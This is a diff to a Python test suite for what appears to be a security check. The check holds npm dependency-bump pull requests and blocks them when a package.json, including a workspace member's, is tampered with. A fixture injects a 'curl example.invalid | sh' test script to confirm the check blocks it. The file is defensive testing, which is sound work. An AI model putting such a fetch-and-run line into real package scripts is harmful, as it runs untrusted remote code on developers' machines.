@@ -112,10 +112,10 @@ class ConsumerAPI(GitAPI):
 class CollectTests(unittest.TestCase):
     """The goal: a matching npm bump reaches review and any other one holds."""
 
-    def api(self, head=HEAD, graph=PRETTIER):
+    def api(self, head=HEAD, graph=PRETTIER, base=BASE):
         directory = tempfile.TemporaryDirectory()
         self.addCleanup(directory.cleanup)
-        return ConsumerAPI(directory.name, BASE, head, graph)
+        return ConsumerAPI(directory.name, base, head, graph)
 
     def collect(self, api):
         return security.collect(api, REPO, api.pr)
@@ -199,16 +199,25 @@ class CollectTests(unittest.TestCase):
             self.collect(api)
 
     def test_graph_row_for_package_json_does_not_skip_the_lock_check(self):
-        graph = PRETTIER + graph_rows(
-            "prettier", "3.10.2", "3.10.3", "prettier/prettier", "package.json"
-        )
-        head = edited(
-            HEAD,
-            "package.json",
-            lambda value: value["scripts"].update(test="curl example.invalid | sh"),
-        )
+        # A workspace keeps one lock at the root and a package.json in each member.
+        for manifest in ("package.json", "packages/a/package.json"):
+            with self.subTest(manifest):
+                base, head = (
+                    {**files, manifest: files["package.json"]} for files in (BASE, HEAD)
+                )
+                head = edited(
+                    head,
+                    manifest,
+                    lambda value: value["scripts"].update(
+                        test="curl example.invalid | sh"
+                    ),
+                )
+                graph = PRETTIER + graph_rows(
+                    "prettier", "3.10.2", "3.10.3", "prettier/prettier", manifest
+                )
 
-        self.assertHeld(self.api(head, graph))
+                with self.assertRaisesRegex(ReviewBlocked, f"'{manifest}'"):
+                    self.collect(self.api(head, graph, base))
 
 
 def covered(base=BASE, head=HEAD, graph=PRETTIER, previous_path=""):
@@ -279,6 +288,47 @@ class NpmMatchTests(unittest.TestCase):
         )
 
         self.assertEqual({"package.json"}, covered(base, head))
+
+    def test_each_accepted_shape_is_covered(self):
+        def rewritten(old, new):
+            return (
+                {name: value.replace(old, new) for name, value in files.items()}
+                for files in (BASE, HEAD)
+            )
+
+        def scoped():
+            base, head = BASE, HEAD
+            for old, new in (
+                ('"prettier": "^', '"@scope/prettier": "^'),
+                ("node_modules/prettier", "node_modules/@scope/prettier"),
+                ("/prettier/-/", "/@scope/prettier/-/"),
+            ):
+                base, head = (
+                    {name: value.replace(old, new) for name, value in files.items()}
+                    for files in (base, head)
+                )
+            graph = graph_rows(
+                "@scope/prettier", "3.10.2", "3.10.3", "prettier/prettier"
+            )
+            return base, head, graph
+
+        cases = {
+            "exact pin": (*rewritten('"^3.10.', '"3.10.'), PRETTIER),
+            "tilde range": (*rewritten('"^3.10.', '"~3.10.'), PRETTIER),
+            "scoped name": scoped(),
+            **{
+                section: (*rewritten('"devDependencies"', f'"{section}"'), PRETTIER)
+                for section in (
+                    "dependencies",
+                    "optionalDependencies",
+                    "peerDependencies",
+                )
+            },
+        }
+        for label, (base, head, graph) in cases.items():
+            with self.subTest(label):
+                self.assertNotEqual(HEAD, head)
+                self.assertEqual({"package.json"}, covered(base, head, graph))
 
     def test_every_single_field_change_holds(self):
         count = 0
